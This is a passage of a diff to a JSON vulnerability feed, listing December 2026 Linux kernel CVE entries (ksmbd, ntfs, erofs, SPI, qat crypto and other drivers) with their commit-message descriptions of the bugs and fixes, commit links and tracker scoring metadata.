+      "title": "ksmbd: do not read past the DACL in the access denied debug message",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nksmbd: do not read past the DACL in the access denied debug message\n\nWhen smb_check_perm_dacl() falls back to the POSIX ACL and then denies\nthe request, its debug message prints the access mask of the ACE that\nthe second DACL walk stopped at. On that path the walk ran to the end\nof the DACL, so the pointer is one past the last ACE. If the DACL is\nthe last part of the stored security descriptor, the message reads 4\nbytes past the buffer, and KASAN reports a slab-out-of-bounds read in\nsmb_check_perm_dacl().\n\nPrint the requested and allowed masks instead. They are what the check\ncompares.",
+      "published": "2026-12-05T01:25:13.377Z",
+      "updated": "2026-12-05T03:19:54.143",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/edf66403d6a590fbe32b7904ccbf401498165f1e",
+        "https://git.kernel.org/stable/c/97681e33ec605e5dfabfed7df58e1a879365523e",
+        "https://git.kernel.org/stable/c/8e332d59d71200487156332a6a1f8138d0588fb0",
+        "https://git.kernel.org/stable/c/63e00a23557bdd5da71eb5cd7eac79ee976fc362",
+        "https://git.kernel.org/stable/c/f4fbf803c2575e22e2573544308e1e29c80ee4ee",
+        "https://git.kernel.org/stable/c/8f3be5f54a9447ec10346e28835e7368e40b5e9d",
+        "https://git.kernel.org/stable/c/8296a64df5448548f410fb246c1d88a93609602b"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143428",
+      "aliases": [],
+      "title": "wifi: rsi: Skip TX aggregation setup for non-QoS frames",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nwifi: rsi: Skip TX aggregation setup for non-QoS frames\n\nWhen transmitting a non-QoS unicast frame to a station in AP mode,\nrsi_core_xmit() assigns IEEE80211_NONQOS_TID (16) to tid. The station\nlookup succeeds, allowing tid to index start_tx_aggr[], which has only\nIEEE80211_NUM_TIDS (16) elements. This causes an out-of-bounds read and,\nif the value read is zero, an out-of-bounds write.\n\nOnly access the aggregation state for tids below IEEE80211_NUM_TIDS,\nexcluding the non-QoS sentinel from TX aggregation setup.\n\nFound by Linux Verification Center (linuxtesting.org) with SVACE.",
+      "published": "2026-12-05T01:25:14.348Z",
+      "updated": "2026-12-05T03:19:54.270",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/ea70ee0d4d5626703569f6daf47231c39aa8e674",
+        "https://git.kernel.org/stable/c/5b11d0b1a04e09e74b9a7a2d61e438fee079ac10",
+        "https://git.kernel.org/stable/c/3ae8aa12e8648a9a8dc8c44a0b8384c201800c79",
+        "https://git.kernel.org/stable/c/e4deeded5cd41bc16ac258ebf4c626953bc893a8",
+        "https://git.kernel.org/stable/c/f5c3c96c2d736299383c3d162f4e5f71f5acb31b",
+        "https://git.kernel.org/stable/c/fe21e3acd4ba27e33d0d14eab902d5aca0867484",
+        "https://git.kernel.org/stable/c/a2afdca7efb24989122771f94cccf2312d0f2720",
+        "https://git.kernel.org/stable/c/71f756a4c064b0312f46617c20893ecc17c332e4"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143429",
+      "aliases": [],
+      "title": "dmaengine: qcom: bam_dma: free interrupt before the clock in error path",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ndmaengine: qcom: bam_dma: free interrupt before the clock in error path\n\nThe BAM interrupt is requested with a devres helper and so on error it's\nfreed after probe() returns. We disable the clock before freeing or\nmasking it so it may still fire and we may end up reading BAM registers\nwith clock disabled.\n\nStop using devres for interrupts as we free it in remove() manually\nanyway. Add an appropriate label and free the interrupt before disabling\nthe clock in error path and in remove().",
+      "published": "2026-12-05T01:25:15.324Z",
+      "updated": "2026-12-05T03:19:54.413",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/38e558a0e2e0a8350d10cc056ccb655387f83278",
+        "https://git.kernel.org/stable/c/2f6764f72911f7fad6e27c9cfdf76b52ebf77777",
+        "https://git.kernel.org/stable/c/b665e7fd3397bc85443ce4dc8a69f1ce796cc40a",
+        "https://git.kernel.org/stable/c/29f85073013a7013576ddd2e7d3158226b165a11",
+        "https://git.kernel.org/stable/c/690ac3d6b408e723cce9cb5816e7185622acacef",
+        "https://git.kernel.org/stable/c/7e303ef054e70d74de5cad6e3f209326e06a979b",
+        "https://git.kernel.org/stable/c/a05dcd38b4d158f7325ae1831f9b516e71351bd8",
+        "https://git.kernel.org/stable/c/82eed160cfa7a296ae4eb5acb8dd8f493323eea7"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143430",
+      "aliases": [],
+      "title": "assoc_array: don't lose objects when a root shortcut is split at level 4",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nassoc_array: don't lose objects when a root shortcut is split at level 4\n\nassoc_array_insert_mid_shortcut() takes level, the level of the node\nholding the shortcut as assoc_array_walk() reports it, and adds\nASSOC_ARRAY_LEVEL_STEP to get the level of a node in that shortcut's\nplace.  If the new key first differs from the shortcut no further in\nthan that, no shortcut is made in front of the split, and new_n0 takes\nthe old shortcut's place directly.\n\nA shortcut at the root is held by no node.  assoc_array_walk() reports\nlevel 0 for it, and whatever takes its place is the root, which is read\nat level 0.  So when the new key first differs from a root shortcut in\nbits 4-7, diff is 4, no shortcut is made in front, and new_n0, whose\nslots are indexed by bits 4-7, becomes the root and is indexed by bits\n0-3.  Objects already in the array can no longer be found, and the new\none lands in a slot its key does not select.\n\nEighteen keys are enough: seventeen that agree on bits 0-7 make the root\na shortcut, and one that agrees with them on bits 0-3 only splits it.\nThree of the eighteen objects can then not be found, and inserting one\nof those keys again adds a second object instead of replacing it.\n\nOnly add the step for a shortcut that hangs from a node.  A root\nshortcut split at level 4 then gets a shortcut in front of the split\nthat ends at level 4, as assoc_array_insert_into_terminal_node() already\nmakes when the leaves of a full root node first differ there.\n\nFound by a userspace test that builds a shortcut ending at every level\nand splits it at every level inside it, from the root and from a node:\nevery split of a root shortcut at level 4 failed, and nothing else did.",
+      "published": "2026-12-05T01:25:16.283Z",
+      "updated": "2026-12-05T03:19:54.557",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/8c3ec98127caa4b789df10cd25ae5502bbe0a804",
+        "https://git.kernel.org/stable/c/da0c5e0ea36153488ebc87c1b5af6696601e665b",
+        "https://git.kernel.org/stable/c/ae89c62ddd211e4b179660a91b58f801e35c30bc",
+        "https://git.kernel.org/stable/c/ec1eace9490083e495c6f0e7738dcdcfe38d7adb",
+        "https://git.kernel.org/stable/c/f4bd73f6c2d41cf80828ecbceaae76a95528e8f4",
+        "https://git.kernel.org/stable/c/aadaf6c7af2e5709e1ae4f19684403a541b3a54c",
+        "https://git.kernel.org/stable/c/eb7793e6bb05627e1259d85b7910988c5540b074",
+        "https://git.kernel.org/stable/c/20b436c1ae8d37032f888c725915729830dc52f2"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143402",
+      "aliases": [],
+      "title": "erofs: hold real inodes for shared files",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nerofs: hold real inodes for shared files\n\nEROFS page cache sharing uses shared inodes. However, a mmaped VMA\nkeeps the shared file even after the corresponding fd is closed, while\ncurrently the real inode is never held by any reference associated\nwith the shared file.\n\nAs a result, the real inode could be evicted and removed from the\nshared inode's list while the page fault can still invoke on the\nshared inode's address space, which causes no candidate is\nsuccessfully acquired by erofs_real_inode().\n\nFix this by simply keeping the original inode in the shared backing\nfile's private data.\n\nAlso replace confusing \"realfile\"/\"rf\" names with \"sf\" (sharedfile)\nto unify the terms as well as nullify realinode in erofs_real_inode()\nto avoid returning an uninitialized pointer.",
+      "published": "2026-12-05T01:20:28.318Z",
+      "updated": "2026-12-05T03:19:50.317",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/6d522543220915cbe36948730d006c88d993fa45",
+        "https://git.kernel.org/stable/c/7259fb011c14977661b7a4680886b466a3089ea7"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143403",
+      "aliases": [],
+      "title": "ntfs: fail the mount when $MFT's data size exceeds its allocation",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nntfs: fail the mount when $MFT's data size exceeds its allocation\n\nntfs_read_inode_mount() takes $MFT's i_size from data_size without\nchecking it against allocated_size, unlike the resident case in\nntfs_read_locked_inode().  mft records between the two are not on disk.\n\nOn a crafted volume with 512-byte clusters whose $MFT is cut to 4\nclusters while data_size still says 27 records, reading the folio\nholding records 0-3 finds the end of the runlist at vcn 4.  An unpatched\nkernel hangs there on the folio lock, as in \"ntfs: fail the mount when\n$MFT needs its own extent records\".  With the previous patch vcn 4-7 are\npast the allocation and so read as a hole: records 2 and 3 come back as\nzeros and the mount carries on until check_mft_mirror() finds the zeroed\nrecord 2.\n\nRefuse such a $MFT before anything is read through it.  The mount now\nfails with:\n\n  ntfs: (device vda): ntfs_read_inode_mount(): $MFT data size 27648\n    exceeds its allocated size 2048. $MFT is corrupt. Run chkdsk.\n\nfs/ntfs3 rejects any non-resident attribute whose data_size exceeds its\nallocated size.  This patch checks only $MFT; the next one covers the\nother non-resident attributes.",
+      "published": "2026-12-05T01:20:29.256Z",
+      "updated": "2026-12-05T03:19:50.447",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/6aa650510f6607b6df8b0626f6370ca47da68eee",
+        "https://git.kernel.org/stable/c/82a5e003ef09113c10b791d687297ef455bb1552"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143404",
+      "aliases": [],
+      "title": "mfd: tps65217: Fix NULL pointer dereference on IRQ init failure",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nmfd: tps65217: Fix NULL pointer dereference on IRQ init failure\n\ntps65217_probe() ignores the return value of tps65217_irq_init(), so\nwhen the irq domain creation fails the probe still completes and the\ndriver ends up bound with a NULL tps->irq_domain. Unloading the\nmodule then makes tps65217_remove() call irq_domain_remove() on the\nNULL pointer and oops the kernel. On top of that, irq_find_mapping()\nmay fall back to the default irq domain and dispose of mappings that\nbelong to other interrupt controllers.\n\nCheck the return value and abort the probe on failure so the error\nis reported and no inconsistent state is left for removal.",
+      "published": "2026-12-05T01:20:30.166Z",
+      "updated": "2026-12-05T03:19:50.553",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/9e8e7cab0a2160e050feb598e446a96b1d83c161",
+        "https://git.kernel.org/stable/c/f737daee71212bb027ced6403b1663e3775708c2",
+        "https://git.kernel.org/stable/c/39be48ca2c2cee1b45783d8936aaa64c3fca1c78",
+        "https://git.kernel.org/stable/c/731621d9e660cc9ba949ae5535f9f8a94d2c7f69",
+        "https://git.kernel.org/stable/c/d7de4e8da81f6185e45bd318aa20fa0037debba4",
+        "https://git.kernel.org/stable/c/c4ac68d07c812bf59a62d399a79e8fa4ca3fdf58",
+        "https://git.kernel.org/stable/c/63d3cd4810577cb5c84816c3a1397a9acbf4e6fe",
+        "https://git.kernel.org/stable/c/0473a5b0663663b75573bf284beb77459e07c461"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143405",
+      "aliases": [],
+      "title": "spi: npcm-fiu: limit UMA data_size to the 16-byte staging buffer",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nspi: npcm-fiu: limit UMA data_size to the 16-byte staging buffer\n\nnpcm_fiu_uma_read() and npcm_fiu_uma_write() use a 16-byte on-stack\nstaging buffer (u32 data_reg[4]) and move data_size bytes to or from\nit. data_size comes straight from op->data.nbytes, which is supplied\nby the SPI MEM operation and is not bounded by the driver:\nnpcm_fiu_exec_op() only validates op->addr.nbytes, and no\nadjust_op_size callback truncates the transfer to the controller FIFO\nsize.\n\nA SPI MEM operation with addr.nbytes == 0 and data.nbytes > 16\ntherefore overflows data_reg[] on the kernel stack (write path) or\nreads past it (read path), corrupting the stack.\n\nReject data_size larger than the staging buffer in both UMA helpers\nby returning -EOPNOTSUPP, so spi_mem falls back to the generic SPI\nmessage path. The chunked path in npcm_fiu_manualwrite() always passes\nat most CHUNK_SIZE bytes, so it is unaffected.",
+      "published": "2026-12-05T01:20:31.144Z",
+      "updated": "2026-12-05T03:19:50.693",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/9e1599fbe20adf051cbed019b7827479a23da8b7",
+        "https://git.kernel.org/stable/c/2df0db1ab5e8b586f89920da72cfeffcac4d14ba",
+        "https://git.kernel.org/stable/c/9eca0f33f7f6a35d1507cfde6b73a611fa6f2692",
+        "https://git.kernel.org/stable/c/320a86166cf323a982255b6af5c86325f5be2f1c",
+        "https://git.kernel.org/stable/c/5475d9ec0ad89d69356a7084dad612c4d61480be",
+        "https://git.kernel.org/stable/c/4a8f333446c10d361782aa4dcb7833d30cf5c154",
+        "https://git.kernel.org/stable/c/07b9c1c9c9cac5e80725e1822631091d2a31681f",
+        "https://git.kernel.org/stable/c/f0be928a41384ea93c876364f360779f70359249"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143406",
+      "aliases": [],
+      "title": "spi: jcore: fix divide-by-zero when speed_hz is zero",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nspi: jcore: fix divide-by-zero when speed_hz is zero\n\njcore_spi_baudrate() computes hw->clock_freq / 2 / speed without\nvalidating speed. The SPI core fills transfer.speed_hz from\nspi->max_speed_hz when it is zero, and jcore_spi_probe() never sets\nhost->max_speed_hz, so the clamp in __spi_setup() is skipped. A\nspi_device created via the sysfs new_device interface (or a DT node\nwithout spi-max-frequency) therefore has max_speed_hz == 0, and any\nSPI_IOC_MESSAGE transfer reaches jcore_spi_baudrate() with speed == 0,\ncausing a division by zero and a kernel panic.\n\nClamp speed to a minimum of 1 Hz before the division so the divisor is\nnever zero. The computed divider then truncates to the register field\nwidth and the transfer simply runs at the slowest supported rate.\n\nVerified by inspection of the __spi_setup() clamp and\n__spi_validate()'s speed_hz handling; the division-by-zero path\nrequires the J-Core controller, which was not available.",
+      "published": "2026-12-05T01:20:32.065Z",
+      "updated": "2026-12-05T03:19:50.840",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/10982e43876212fe06ec00cff936b0569e5ab7ee",
+        "https://git.kernel.org/stable/c/9345692144d3645809a3cb9cede27a56ba52af11",
+        "https://git.kernel.org/stable/c/da62913b94dbd804426c420ec9305e3d13da86fd",
+        "https://git.kernel.org/stable/c/d1e2ec9dc7f7ef3a6beedcdc150537423c717a49",
+        "https://git.kernel.org/stable/c/fd745ddad8f94cc9b28c4ac3a86ec9b803ec2996",
+        "https://git.kernel.org/stable/c/9c9bbb6a878056447dac471bbe73b4aa93085b01",
+        "https://git.kernel.org/stable/c/1b8f9d14d2961f894035e3246307cf32fca52c30",
+        "https://git.kernel.org/stable/c/7db773075501248893c22b11bedc6745d6d0be45"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143407",
+      "aliases": [],
+      "title": "crypto: qat - fix use of destroyed vf2pf_lock on VF restart",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ncrypto: qat - fix use of destroyed vf2pf_lock on VF restart\n\nadf_dev_stop_async() sends the RESTARTING_COMPLETE message after\nadf_dev_down() has returned, but adf_dev_down() already destroyed the\nlock that message takes.\n\nBoth run in sequence in the same worker, so every PF restart locks a\ndestroyed mutex. With CONFIG_DEBUG_MUTEXES on a dh895xcc with 32 host-bound\nVFs this trips on the first PF reset:\n\n  DEBUG_LOCKS_WARN_ON(lock->magic != lock)\n  WARNING: kernel/locking/mutex.c:159 at mutex_lock+0x171/0x1c0\n  Workqueue: adf_vf_stop_wq adf_dev_stop_async [intel_qat]\n  Call Trace:\n   adf_gen2_pfvf_send+0x210/0x530 [intel_qat]\n   adf_vf2pf_notify_restart_complete+0x55/0x80 [intel_qat]\n   adf_dev_stop_async+0xdb/0x140 [intel_qat]\n\nThe notification cannot move before adf_dev_down(): the PF waits for it\nbefore its own reset and the VF must tear down its rings first.\n\nvf2pf_lock protects the VF2PF CSR and is unrelated to the PF2VF bottom half\nit is initialised alongside. Tie its lifetime to the accel device, next to\nstate_lock in adf_devmgr_add_dev()/adf_devmgr_rm_dev(), so it stays valid\nfor messages sent outside the device up/down cycle. It is only touched for\nVFs, which set is_vf before adf_devmgr_add_dev() and keep it set until\nadf_devmgr_rm_dev().",
+      "published": "2026-12-05T01:20:32.992Z",
+      "updated": "2026-12-05T03:19:50.980",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/3377a6a9ebb921829767524bf801b720c822b51d",
+        "https://git.kernel.org/stable/c/335a0eaaa0d72197c52ba7230c869ef587904109",
+        "https://git.kernel.org/stable/c/0ef0d14f1b2641e274599c82e639f50facac2d8d",
+        "https://git.kernel.org/stable/c/4921634ac0a9a65aaa5e41308aabda3d3f562ee3"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143408",
+      "aliases": [],
+      "title": "crypto: qat - initialise state_lock on every path in adf_devmgr_add_dev()",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\ncrypto: qat - initialise state_lock on every path in adf_devmgr_add_dev()\n\nstate_lock is initialised at the end of adf_devmgr_add_dev(), but the VF\non host path whose id mapping already exists returns earlier via\n'goto unlock'. That mapping outlives the VF, so this path is taken every\ntime a VF is recreated on a BDF that already hosted one, e.g.:\n\n\techo 0 > sriov_numvfs\n\techo 32 > sriov_numvfs\n\naccel_dev is freshly allocated on each probe, so state_lock is left zeroed\nand adf_dev_up() takes an uninitialised mutex. With CONFIG_DEBUG_MUTEXES\nthis is reported on a dh895xcc with 32 host-bound VFs:\n\n  DEBUG_LOCKS_WARN_ON(lock->magic != lock)\n  WARNING: kernel/locking/mutex.c:159 at mutex_lock+0x171/0x1c0\n  Call Trace:\n   adf_dev_up+0x27/0xe0 [intel_qat]\n   adf_probe+0x700/0xa80 [qat_dh895xccvf]\n   local_pci_probe+0xd5/0x190\n\nThe same happens on teardown when adf_dev_down() locks it again.\n\nInitialise the lock next to the other per-device state, before the tables\nare updated, so it is done on every path.",
+      "published": "2026-12-05T01:20:33.900Z",
+      "updated": "2026-12-05T03:19:51.107",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/2bd1bac960fae5d723dc8e8ae4b86035530879bd",
+        "https://git.kernel.org/stable/c/c3c7372d7bafdce29d0bdc46c9eab9818824df55",
+        "https://git.kernel.org/stable/c/c8bb6220a64bc19451412190f48da637f8000562",
+        "https://git.kernel.org/stable/c/741ac7c9673e65e5b2c02249ca9cf9c133ff21d6",
+        "https://git.kernel.org/stable/c/486ed582d83aa64c4f7c25823944ea761c5d0036",
+        "https://git.kernel.org/stable/c/4ad7c1bd5f3dcd3fd6efbb068d6ee2a68dddfece"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143409",
+      "aliases": [],
+      "title": "sh: intc: Sort the prio and sense lists after filling them",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nsh: intc: Sort the prio and sense lists after filling them\n\nregister_intc_controller() sorts d->prio and d->sense right after\nallocating them, with hw->nr_prio_regs and hw->nr_sense_regs as the\nelement count. The lists hold hw->nr_vectors entries and are only\nfilled later, by intc_register_irq().\n\nOn SH7785, sh7785-irq0123 and sh7785-irq4567 have four vectors but the\nSoC's eleven priority registers, so sort() swaps 88 bytes in a 32 byte\nkmalloc object at boot. slub_debug=FZPU reports \"Right Redzone\noverwritten\" in kmalloc-32, and v6.5 and v6.6 panic in\n__kmem_cache_alloc_node() while registering sh7785-irq0123.\n\nFound with a custom QEMU model of the SH7785LCR. On it, v6.4\nsh7785lcr_defconfig boots with SLAB, the defconfig default before v6.5,\nand hangs before the console is up when built with SLUB.\n\nSort the lists once all vectors are registered, with the number of\nentries that were added.",
+      "published": "2026-12-05T01:20:34.863Z",
+      "updated": "2026-12-05T03:19:51.247",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
+        "https://git.kernel.org/stable/c/da79df48347ad484522cd3cc193b5ec4f7d39ca6",
+        "https://git.kernel.org/stable/c/89486bae25ce1c385cf2601d05f9ea4c4899a3bf",
+        "https://git.kernel.org/stable/c/6ef3f2107651f4bcdae90aecea3f85badf7ccd44",
+        "https://git.kernel.org/stable/c/16d83a039d03eccd0d26e84975fd504b2a073cb6",
+        "https://git.kernel.org/stable/c/32f64839b58d2b0e846204eca3934f9d9719116a",
+        "https://git.kernel.org/stable/c/35acdbaaddd2e69882edea445122e484b59a2c1e",
+        "https://git.kernel.org/stable/c/b46e228b2a1096fcae61bbf4eedffe1349cee788",
+        "https://git.kernel.org/stable/c/94a219eda3b5fb1d1753a5ecf28b171c8f308a27"
+      ],
+      "exploit_ref": false,
+      "kev": false,
+      "kev_date_added": "",
+      "ransomware": false,
+      "ssvc_exploitation": "",
+      "epss": null,
+      "epss_percentile": null,
+      "x_mentions": null,
+      "sources": [
+        "cve.org",
+        "nvd"
+      ],
+      "category": "vuln",
+      "resolved_at": "",
+      "first_seen": "2026-12-05T07:49:38.496477+00:00",
+      "matched": [
+        "linux-kernel"
+      ],
+      "match_type": "keyword",
+      "tier": 1,
+      "score": 21.0,
+      "level": "low",
+      "score_breakdown": {
+        "popularity": 21.0
+      },
+      "ai_analysis": ""
+    },
+    {
+      "id": "CVE-2026-143410",
+      "aliases": [],
+      "title": "fbdev: ssd1307fb: check for fb_deferred_io_init() error",
+      "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nfbdev: ssd1307fb: check for fb_deferred_io_init() error\n\nfb_deferred_io_init() allocates deferred I/O state, populating\ninfo->fbdefio_state, or leaving it NULL if an error occurs.\n\nCurrently ssd1307fb_probe() ignores its return value.\n\nTherefore if an error arises in fb_deferred_io_init() (for instance, due\nto an allocation failure) info->fbdefio_state is left NULL.\n\nWhen the file is subsequently opened, fb_open() will dereference a NULL\npointer (calling fb_deferred_io_open()).\n\nFix this by checking for the error.",
+      "published": "2026-12-05T01:20:35.803Z",
+      "updated": "2026-12-05T03:19:51.393",
+      "cvss": null,
+      "cvss_vector": "",
+      "severity": "",
+      "cpes": [],
+      "packages": [],
+      "vendor_products": [
+        "Linux Linux"
+      ],
+      "references": [
